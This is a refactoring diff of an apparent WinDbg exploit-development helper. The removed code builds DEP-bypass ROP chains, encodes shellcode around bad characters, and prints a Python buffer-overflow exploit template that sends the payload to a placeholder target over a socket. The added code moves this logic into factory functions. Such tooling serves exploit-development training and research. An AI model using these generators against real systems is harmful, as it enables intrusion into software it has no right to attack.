-              (c) => c.writable === true
-            );
-            if (cave) {
-              const caveAddr = String((_f = cave.address) != null ? _f : "");
-              const addrMatch = /0x([0-9a-fA-F]+)/i.exec(caveAddr);
-              if (addrMatch) {
-                bufAddr = `0x${addrMatch[1]}`;
-                const caveSize = (_g = cave.size) != null ? _g : "?";
-                info(`Buffer: ${bufAddr} (code cave, ${caveSize} bytes, module: ${(_h = cave.module) != null ? _h : "?"})`);
-              }
-            } else {
-              allWarnings.push("Code caves found but none confirmed writable. Pass buf address, or verify with !vprot.");
-              warn("Code caves found but none writable \u2014 use buf parameter or verify with !vprot");
-            }
-          }
-        } catch (err) {
-          bufDiscoveryError = err instanceof Error ? err.message : String(err);
-        }
-        if (!bufAddr) {
-          const reason = bufDiscoveryError ? ` (code_caves error: ${bufDiscoveryError})` : "";
-          allWarnings.push(`Could not auto-discover writable buffer${reason}. Pass buf address, or run: dx @$osed().code_caves(module)`);
-          warn("Writable buffer not found \u2014 use buf parameter or run code_caves()");
-          bufAddr = "BUF";
-        }
-      }
-      let retGadgetAddr;
-      let retGadgetSeq = "";
-      const jmpEspCandidates = currentRopCorpus.query({
-        capability: "DISPATCH_JMP_REGISTER",
-        executableOnly: true
-      });
-      const jmpEsp = jmpEspCandidates.find((g) => {
-        const cap = g.capabilities.find((c) => c.kind === "DISPATCH_JMP_REGISTER");
-        return cap && cap.register === "esp";
-      });
-      if (jmpEsp) {
-        retGadgetAddr = firstKnownAddress(jmpEsp);
-        retGadgetSeq = jmpEsp.instructions.map((i) => i.normalizedText || i.originalText).join(" ; ");
-      }
-      let retAddrWord;
-      if (options.retAddr !== void 0) {
-        const ra = typeof options.retAddr === "number" ? `0x${(options.retAddr >>> 0).toString(16)}` : String(options.retAddr).trim();
-        if (/^(0x)?[0-9a-fA-F]+$/.test(ra)) {
-          retAddrWord = { value: parseInt(ra.replace(/^0x/i, ""), 16) >>> 0, comment: "return address (user-supplied)" };
-        } else {
-          retAddrWord = { placeholder: ra.toUpperCase(), comment: "return address (user-supplied placeholder)" };
-        }
-      } else if (retGadgetAddr !== void 0) {
-        retAddrWord = { value: Number(retGadgetAddr), comment: `return via: ${retGadgetSeq}` };
-        info(`Return gadget: ${hex32(retGadgetAddr)} \u2014 ${retGadgetSeq}`);
-      } else {
-        retAddrWord = { placeholder: "RETADDR", comment: "return address \u2014 find jmp esp or similar" };
-        allWarnings.push("No jmp esp gadget found for post-call return. Supply retAddr or find one with: rop.query({capability: 'DISPATCH_JMP_REGISTER'})");
-        warn("No jmp esp found \u2014 supply retAddr or query the corpus");
-      }
-      let writableWord;
-      if (options.writable !== void 0) {
-        writableWord = { value: Number(options.writable) >>> 0, comment: "writable dword (out-param sink)" };
-      } else {
-        const bufParsed = /^0x([0-9a-fA-F]+)$/i.exec(bufAddr);
-        if (bufParsed) {
-          writableWord = { value: parseInt(bufParsed[1], 16) + 256 >>> 0, comment: "writable dword (BUF+0x100, out-param sink)" };
-        } else {
-          writableWord = { placeholder: "WRITABLE", comment: "any writable dword for out-param" };
-        }
-      }
-      const frame = buildExploitFrame(strategyName, retAddrWord, writableWord);
-      const frameSpec = frame.map((w) => {
-        if (w.derefSlot !== void 0) return `[${hex32(w.derefSlot)}]`;
-        if (w.placeholder) return w.placeholder;
-        return hex32(w.value);
-      }).join(" ");
-      let chainPlan;
-      if (iatSlotAddr !== void 0) {
-        chainPlan = planSlotDispatch(
-          currentRopCorpus,
-          /^0x[0-9a-fA-F]+$/i.test(bufAddr) ? { value: parseInt(bufAddr.replace(/^0x/i, ""), 16) >>> 0 } : { placeholder: bufAddr.toUpperCase() },
-          iatSlotAddr,
-          frame,
-          badchars,
-          buildStableAddressPredicate(),
-          entrySkew
-        );
-        if (chainPlan.success) {
-          info(`Chain: ${chainPlan.steps.length} steps, ${chainPlan.stackBytes} bytes`);
-          if (chainPlan.placeholders.length > 0) {
-            info(`Placeholders to resolve: ${chainPlan.placeholders.join(", ")}`);
-          }
-        } else {
-          for (const u of chainPlan.unsatisfied) {
-            allWarnings.push(u);
-            warn(u);
-          }
-        }
-      }
-      let encodeResult;
-      if (shellcodeHex.trim().length > 0) {
-        try {
-          const encResult = registry.execute("encode", {
-            shellcode: shellcodeHex,
-            exclude: badchars.length > 0 ? badchars : [0, 10, 13]
-          });
-          if (encResult.success && encResult.findings.length > 0) {
-            encodeResult = encResult.findings[0];
-            info(`Shellcode: ${encodeResult.totalSize} bytes (key: ${encodeResult.keyHex}, stub: ${encodeResult.stubSize} bytes)`);
-          } else {
-            for (const e of encResult.errors) allErrors.push(e);
-            for (const w of encResult.warnings) allWarnings.push(w);
-          }
-        } catch (err) {
-          allWarnings.push(`Shellcode encoding failed: ${err instanceof Error ? err.message : String(err)}`);
-        }
-      }
-      section("Python Exploit");
-      pythonLines.push("#!/usr/bin/env python3");
-      pythonLines.push(`# ${strategyName} DEP bypass exploit \u2014 generated by osed-windbg rop.generate()`);
-      pythonLines.push("import socket");
-      pythonLines.push("from struct import pack");
-      pythonLines.push("");
-      pythonLines.push("# ---- Configuration ----");
-      pythonLines.push(`target_host = "192.168.1.100"  # TODO: set target`);
-      pythonLines.push(`target_port = 9999             # TODO: set port`);
-      pythonLines.push(`total_length = 5000             # TODO: set buffer size`);
-      if (options.offset !== void 0) {
-        pythonLines.push(`offset = ${Number(options.offset)}                  # EIP offset from triage/pattern_offset`);
-      } else if (cachedEipOffset !== void 0) {
-        pythonLines.push(`offset = ${cachedEipOffset}                  # EIP offset auto-captured from last triage() pattern match \u2014 verify`);
-      } else {
-        pythonLines.push(`offset = 0                     # TODO: set EIP offset from triage/pattern_offset`);
-      }
-      pythonLines.push("");
-      const genPtrSize = getPointerSize();
-      const genPackFmt = packFormat(genPtrSize);
-      if (chainPlan == null ? void 0 : chainPlan.success) {
-        pythonLines.push("# ---- ROP Chain ----");
-        pythonLines.push('rop = b""');
-        for (const step of chainPlan.steps) {
-          const word = step.kind === "gadget" ? hexWord(step.address, genPtrSize) : (_i = step.placeholder) != null ? _i : hexWord(step.value, genPtrSize);
-          pythonLines.push(`rop += pack("${genPackFmt}", ${word})  # ${step.comment}`);
-        }
-        pythonLines.push("");
-      } else {
-        pythonLines.push("# ---- ROP Chain (could not auto-build \u2014 see warnings) ----");
-        pythonLines.push('rop = b""');
-        pythonLines.push(`# TODO: Build chain manually with rop.slot_call("${bufAddr}", "${iatSlotAddr !== void 0 ? hex32(iatSlotAddr) : "IAT_SLOT"}", "${frameSpec}", "${badchars.map((b) => b.toString(16).padStart(2, "0")).join(" ")}")`);
-        pythonLines.push("");
-      }
-      if (encodeResult) {
-        const combined = encodeResult.combined;
-        const pyBytes = combined.map((b) => `\\x${(b & 255).toString(16).padStart(2, "0")}`).join("");
-        pythonLines.push("# ---- Encoded Shellcode ----");
-        pythonLines.push(`# XOR key: ${encodeResult.keyHex}, stub: ${encodeResult.stubSize} bytes, payload: ${encodeResult.encodedSize} bytes`);
-        const CHUNK = 60;
-        const fullStr = `b"${pyBytes}"`;
-        if (fullStr.length <= 100) {
-          pythonLines.push(`shellcode = ${fullStr}`);
-        } else {
-          pythonLines.push('shellcode = b""');
-          for (let i = 0; i < combined.length; i += CHUNK) {
-            const chunk = combined.slice(i, i + CHUNK);
-            const chunkStr = chunk.map((b) => `\\x${(b & 255).toString(16).padStart(2, "0")}`).join("");
-            pythonLines.push(`shellcode += b"${chunkStr}"`);
-          }
-        }
-        pythonLines.push("");
-      } else if (shellcodeHex.trim().length > 0) {
-        pythonLines.push("# ---- Shellcode (encoding failed \u2014 see warnings) ----");
-        pythonLines.push(`shellcode = b""  # TODO: encode manually with encode("${shellcodeHex.slice(0, 20)}...", badchars)`);
-        pythonLines.push("");
-      } else {
-        pythonLines.push("# ---- Shellcode ----");
-        pythonLines.push('shellcode = b""  # TODO: paste msfvenom output or use encode()');
-        pythonLines.push("");
-      }
-      pythonLines.push("# ---- NOP sled (optional) ----");
-      pythonLines.push('nops = b"\\x90" * 16');
-      pythonLines.push("");
-      pythonLines.push("# ---- Assemble payload ----");
-      pythonLines.push('padding = b"A" * offset');
-      pythonLines.push("# The EIP overwrite: first gadget of the ROP chain");
-      if ((chainPlan == null ? void 0 : chainPlan.success) && chainPlan.steps.length > 0) {
-        const eipStep = chainPlan.steps[0];
-        const eipWord = eipStep.kind === "gadget" ? hexWord(eipStep.address, genPtrSize) : (_j = eipStep.placeholder) != null ? _j : hexWord(eipStep.value, genPtrSize);
-        pythonLines.push(`eip = pack("${genPackFmt}", ${eipWord})  # ${eipStep.comment}`);
-        pythonLines.push(`# rop[${genPtrSize}:] is the rest of the chain (eip already consumed the first word)`);
-        pythonLines.push(`chain_body = rop[${genPtrSize}:]`);
-      } else {
-        pythonLines.push(`eip = pack("${genPackFmt}", 0x41414141)  # TODO: first gadget address`);
-        pythonLines.push("chain_body = rop");
-      }
-      pythonLines.push("");
-      pythonLines.push("payload = padding + eip + chain_body + nops + shellcode");
-      pythonLines.push('payload += b"C" * (total_length - len(payload))');
-      pythonLines.push("");
-      pythonLines.push("# ---- Send ----");
-      pythonLines.push("s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)");
-      pythonLines.push("s.connect((target_host, target_port))");
-      pythonLines.push("# s.recv(1024)  # banner");
-      pythonLines.push("s.send(payload)");
-      pythonLines.push("s.close()");
-      pythonLines.push(`print(f"[*] Sent {len(payload)} bytes to {target_host}:{target_port}")`);
-      for (const line of pythonLines) {
-        print(line);
-      }
-      for (const w of allWarnings) warn(w);
-      for (const e of allErrors) error(e);
-      const rows = [
-        {
-          API: strategyName,
-          "IAT Slot": iatSlotAddr !== void 0 ? hex32(iatSlotAddr) : "not found",
-          Buffer: bufAddr,
-          Chain: (chainPlan == null ? void 0 : chainPlan.success) ? `${chainPlan.steps.length} steps` : "incomplete",
-          Shellcode: encodeResult ? `${encodeResult.totalSize} bytes` : "none",
-          Return: retGadgetAddr !== void 0 ? hex32(retGadgetAddr) : "placeholder"
-        }
-      ];
-      renderRows("Exploit Builder", rows);
-      setResult({
-        command: "rop.generate",
-        args: __spreadProps(__spreadValues({}, options), { resolvedApi: strategyName }),
-        success: ((_k = chainPlan == null ? void 0 : chainPlan.success) != null ? _k : false) && allErrors.length === 0,
-        findings: [{ python: pythonLines, chain: chainPlan, encode: encodeResult }],
-        warnings: allWarnings,
-        errors: allErrors
-      });
-      if ((chainPlan == null ? void 0 : chainPlan.success) && chainPlan.steps.length > 0) {
-        lastGeneratedProofInput = { chain: chainPlan.steps, corpus: currentRopCorpus, api: strategyName };
-      }
-      emitNextSteps("rop.generate", (_l = chainPlan == null ? void 0 : chainPlan.success) != null ? _l : false);
-      return toDxResult("Exploit Builder", rows);
-    };
-    const executeRopProve = (...args) => {
-      var _a;
-      if (args.length === 1 && args[0] === "help") return helperHelp("rop.prove");
-      const controller = new ProofController({
-        adapter: new WinDbgProofAdapter(),
-        store: proofSessionStore,
-        getDefaultInput: () => lastGeneratedProofInput,
-        getCorpus: () => currentRopCorpus,
-        writeText: writeProofText
-      });
-      const options = args.length === 0 ? void 0 : isPlainObject(args[0]) ? args[0] : typeof args[0] === "string" ? { [/^(status|cancel|history|export)$/i.test(args[0]) ? "action" : "mode"]: args[0], orphans: args[1], path: args[2] } : {};
-      const outcome = controller.execute(options);
-      const rows = [];
-      if (outcome.error) {
-        rows.push({ Error: outcome.error });
-      } else if (outcome.history) {
-        for (const session of outcome.history) {
-          rows.push({
-            Session: session.id,
-            State: session.state,
-            Execution: session.executionStatus,
-            Objective: session.objectiveStatus,
-            Checkpoint: `${session.checkpointIndex}/${session.plan.checkpoints.length}`
-          });
-        }
-        if (rows.length === 0) rows.push({ Session: "none", State: "IDLE", Execution: "UNVERIFIED", Objective: "UNVERIFIED", Checkpoint: "0/0" });
-      } else if (outcome.session) {
-        const session = outcome.session;
-        rows.push({
-          Session: session.id,
-          State: session.state,
-          Execution: session.executionStatus,
-          Objective: session.objectiveStatus,
-          Checkpoint: `${session.checkpointIndex}/${session.plan.checkpoints.length}`,
-          Next: session.ownedBreakpoint ? `0x${session.ownedBreakpoint.address.toString(16).toUpperCase().padStart(8, "0")}` : "none",
-          Reason: session.objectiveReason
-        });
-      } else if (outcome.orphanResults) {
-        for (const result3 of outcome.orphanResults) rows.push({ Session: "orphan", State: result3.status, Execution: "UNVERIFIED", Objective: "UNVERIFIED", Checkpoint: "n/a" });
-      }
-      renderRows("ROP Proof", rows);
-      const errors = outcome.error ? [outcome.error] : [];
-      setResult({
-        command: "rop.prove",
-        args: options != null ? options : {},
-        success: outcome.success,
-        findings: [outcome],
-        warnings: ((_a = outcome.session) == null ? void 0 : _a.executionStatus) === "UNVERIFIED" ? ["Execution remains UNVERIFIED."] : [],
-        errors
-      });
-      return toDxResult("ROP Proof", rows);
-    };
+    const executeRopGenerate = createRopGenerateCommand({
+      help: helperHelp,
+      getCorpus: () => currentRopCorpus,
+      noCorpusMessage: NO_ROP_CORPUS_MESSAGE,
+      staleCorpusGuard,
+      findIat: (name) => {
+        var _a, _b;
+        return (_b = (_a = api.sc) == null ? void 0 : _a.iat_find) == null ? void 0 : _b.call(_a, name);
+      },
+      parseBadcharsOption,
+      executeCommand: (name, options) => registry.execute(name, options),
+      buildStableAddressPredicate,
+      getEipOffset: () => cachedEipOffset,
+      renderRows,
+      setResult,
+      saveProofInput: (input) => {
+        lastGeneratedProofInput = input;
+      },
+      emitNextSteps
+    });
+    const executeRopProve = createRopProveCommand({
+      adapter: new WinDbgProofAdapter(),
+      store: proofSessionStore,
+      getDefaultInput: () => lastGeneratedProofInput,
+      getCorpus: () => currentRopCorpus,
+      writeText: writeProofText,
+      help: helperHelp,
+      renderRows,
+      setResult
+    });
     const executeRopVerify = (...args) => {
       var _a, _b, _c, _d, _e, _f;
       if (args.length === 1 && args[0] === "help") {
